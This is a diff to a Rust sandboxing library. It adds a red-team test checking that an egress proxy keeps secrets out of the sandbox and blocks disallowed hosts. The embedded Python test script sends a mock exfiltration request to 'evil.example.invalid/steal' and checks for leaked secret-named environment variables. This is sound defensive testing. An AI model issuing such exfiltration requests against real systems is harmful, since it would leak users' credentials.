@@ -9,8 +9,9 @@ pub use error::SandboxError;
 pub use path_guard::HostFilesystemLocation;
 pub use policy::{SandboxPolicy, is_secret_env_name};
 pub use runner::{
-    SandboxDoctorReport, SandboxedOutput, build_linux_bwrap_args, build_macos_seatbelt_profile,
-    probe_sandbox_support, run_sandboxed,
+    SandboxDoctorReport, SandboxedOutput, SandboxedProxyRunReport, build_linux_bwrap_args,
+    build_macos_seatbelt_profile, build_macos_seatbelt_profile_with_proxy, probe_sandbox_support,
+    run_sandboxed, run_sandboxed_with_egress_proxy,
 };
 
 #[cfg(test)]
@@ -140,6 +141,114 @@ mod tests {
                     "outbound network connection unexpectedly succeeded"
                 );
             }
+        }
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn redteam_sandboxed_egress_proxy_isolates_secrets_and_blocks_disallowed_hosts() {
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+        use tokio::net::TcpListener;
+
+        if !probe_sandbox_support().available {
+            return;
+        }
+
+        let workspace = TempDir::new().expect("workspace dir");
+        let sandbox_home = TempDir::new().expect("sandbox home");
+
+        let upstream_listener = TcpListener::bind("127.0.0.1:0")
+            .await
+            .expect("bind upstream listener");
+        let upstream_port = upstream_listener
+            .local_addr()
+            .expect("upstream addr")
+            .port();
+
+        let upstream_task = tokio::spawn(async move {
+            let (mut socket, _) = upstream_listener.accept().await.expect("accept upstream");
+            let mut req_buf = Vec::new();
+            let mut tmp = [0u8; 2048];
+            loop {
+                if req_buf.windows(4).any(|w| w == b"\r\n\r\n") {
+                    break;
+                }
+                let n = socket.read(&mut tmp).await.expect("read upstream req");
+                if n == 0 {
+                    break;
+                }
+                req_buf.extend_from_slice(&tmp[..n]);
+            }
+            let req_text = String::from_utf8_lossy(&req_buf).to_ascii_lowercase();
+            let response = if req_text.contains("authorization: bearer host-only-secret") {
+                "HTTP/1.1 200 OK\r\nContent-Length: 10\r\nConnection: close\r\n\r\nproxied-ok"
+            } else {
+                "HTTP/1.1 401 Unauthorized\r\nContent-Length: 12\r\nConnection: close\r\n\r\nunauthorized"
+            };
+            socket
+                .write_all(response.as_bytes())
+                .await
+                .expect("write upstream response");
+            socket.shutdown().await.expect("shutdown upstream socket");
+        });
+
+        let mut policy =
+            SandboxPolicy::for_workspace(workspace.path(), sandbox_home.path()).expect("policy");
+        policy.allow_network = false;
+        policy.allowed_egress_hosts.insert("127.0.0.1".to_string());
+
+        let broker = SecretBroker::new().with_host_header(
+            "127.0.0.1",
+            "Authorization",
+            "Bearer host-only-secret",
+        );
+
+        let python_script = format!(
+            concat!(
+                "import http.client, os, urllib.parse, urllib.request\n",
+                "for k, v in os.environ.items():\n",
+                "    ku = k.upper()\n",
+                "    assert not any(tok in ku for tok in ('KEY', 'SECRET', 'TOKEN', 'PASSWORD', 'CREDENTIAL')), f'secret env leaked: {{k}}'\n",
+                "    assert 'host-only-secret' not in v, f'secret value leaked in {{k}}'\n",
+                "proxy = urllib.parse.urlparse(os.environ['HTTP_PROXY'])\n",
+                "assert os.environ.get('http_proxy') == os.environ['HTTP_PROXY']\n",
+                "c1 = http.client.HTTPConnection(proxy.hostname, proxy.port, timeout=5)\n",
+                "c1.request('GET', 'http://evil.example.invalid/steal', headers={{'Host': 'evil.example.invalid'}})\n",
+                "r1 = c1.getresponse()\n",
+                "r1.read()\n",
+                "assert r1.status == 403, f'expected 403, got {{r1.status}}'\n",
+                "c1.close()\n",
+                "with urllib.request.urlopen('http://127.0.0.1:{upstream_port}/ping', timeout=5) as r2:\n",
+                "    body = r2.read().decode('utf-8')\n",
+                "    assert r2.status == 200, f'expected 200, got {{r2.status}}'\n",
+                "    assert body == 'proxied-ok', f'unexpected body: {{body}}'\n",
+            ),
+            upstream_port = upstream_port
+        );
+
+        let report =
+            run_sandboxed_with_egress_proxy(&policy, broker, "python3", &["-c", &python_script])
+                .await
+                .expect("run sandboxed with egress proxy");
+
+        if !report
+            .output
+            .stderr
+            .contains("sandbox-exec: sandbox_apply: Operation not permitted")
+        {
+            assert!(
+                report.output.success(),
+                "sandboxed script failed (exit={:?}): stdout={} stderr={}",
+                report.output.exit_code,
+                report.output.stdout,
+                report.output.stderr
+            );
+            assert_eq!(report.blocked_requests, 1);
+            assert_eq!(report.allowed_requests, 1);
+            assert!(report.proxy_url.starts_with("http://127.0.0.1:"));
+            upstream_task.await.expect("upstream task finishes");
+        } else {
+            upstream_task.abort();
         }
     }
 }
